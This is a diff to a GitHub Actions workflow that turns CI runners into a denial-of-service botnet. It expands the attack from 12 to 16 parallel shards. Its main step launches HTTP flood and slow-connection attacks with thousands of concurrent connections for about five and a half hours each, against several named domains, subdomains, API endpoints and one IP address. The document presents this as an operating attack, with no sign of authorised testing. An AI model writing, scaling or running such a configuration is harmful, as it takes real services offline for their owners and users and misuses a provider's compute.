@@ -10,9 +10,9 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 355
     strategy:
-      max-parallel: 12
+      max-parallel: 16
       matrix:
-        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12]
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16]
     steps:
       - uses: actions/checkout@v4
       - uses: actions/setup-node@v4
@@ -21,16 +21,23 @@ jobs:
       - name: source ip
         run: |
           echo "runner ip: $(curl -s https://api.ipify.org)"
-      - name: hammer all hostnames
+          ulimit -n 65535 || true
+      - name: hammer everything
         run: |
-          node flood.mjs https://hallojanu.me/ -c 3000 -z 19800 --no-keepalive &
-          node flood.mjs https://hallojanu.me/api/health -c 2000 -z 19800 --no-keepalive &
-          node flood.mjs https://sampaimana.hallojanu.me/ -c 2000 -z 19800 --no-keepalive &
-          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 1200 -z 19800 --no-keepalive &
-          node flood.mjs https://gamblerisk.hallojanu.me/ -c 1500 -z 19800 --no-keepalive &
-          node flood.mjs https://tapakgeo.hallojanu.me/ -c 1200 -z 19800 --no-keepalive &
-          node flood.mjs https://ascard.hallojanu.me/ -c 1000 -z 19800 --no-keepalive &
-          python3 slow.py https://hallojanu.me/ -c 4000 &
-          python3 slow.py https://sampaimana.hallojanu.me/ -c 2500 &
-          python3 slow.py https://tapakgeo.web.id/ -c 1500 &
+          node flood.mjs https://hallojanu.me/ -c 4000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/api/projects -c 3000 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/ -c 2500 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 1500 -z 19800 --no-keepalive &
+          node flood.mjs https://gamblerisk.hallojanu.me/api/games -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://tapakgeo.hallojanu.me/ -c 1500 -z 19800 --no-keepalive &
+          node flood.mjs https://ascard.hallojanu.me/ -c 1500 -z 19800 --no-keepalive &
+          node flood.mjs https://context.hallojanu.me/ -c 1000 -z 19800 --no-keepalive &
+          node flood.mjs https://tapakgeo.web.id/ -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://trpl.space/ -c 3000 -z 19800 --no-keepalive &
+          node flood.mjs https://trpl.space/api/projects -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs http://4.197.153.178/ -c 1500 -z 19800 --no-keepalive &
+          python3 slow.py https://hallojanu.me/ -c 6000 &
+          python3 slow.py https://sampaimana.hallojanu.me/ -c 4000 &
+          python3 slow.py https://trpl.space/ -c 5000 &
+          python3 slow.py https://tapakgeo.web.id/ -c 3000 &
           wait
